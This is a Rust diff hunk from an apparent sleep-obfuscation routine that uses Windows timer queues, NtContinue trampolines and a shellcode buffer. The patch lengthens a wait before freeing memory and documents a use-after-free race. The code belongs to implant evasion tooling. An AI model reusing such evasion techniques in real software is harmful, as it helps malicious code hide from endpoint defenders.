@@ -208,9 +208,14 @@ pub fn obfuscated_sleep(duration: Duration) {
         let _ = windows::Win32::System::Threading::DeleteTimerQueueEx(h_timer_queue, INVALID_HANDLE_VALUE);
         let _ = CloseHandle(h_event);
         
-        // Wait briefly for the Thread Pool worker to finish executing the final trampoline and restore its context
-        // before we free the memory it is actively executing from!
-        std::thread::sleep(Duration::from_millis(100));
+        // SAFETY: There is an inherent race condition here. After WaitForSingleObject returns
+        // (triggered by Context 1's SetEvent), the timer queue worker thread is still executing
+        // Context 2's NtContinue to restore the original thread pool context. If we free the
+        // shellcode or obf_vars memory while the worker is still reading from it, we get a
+        // Use-After-Free crash. 500ms provides a generous margin for the NtContinue + context
+        // restore to complete. A tighter approach would be to add a second synchronization
+        // event that the final trampoline signals after context restoration.
+        std::thread::sleep(Duration::from_millis(500));
         
         windows::Win32::System::Memory::VirtualFree(shellcode_addr, 0, windows::Win32::System::Memory::MEM_RELEASE).unwrap();
         std::alloc::dealloc(obf_vars_ptr as *mut u8, layout);
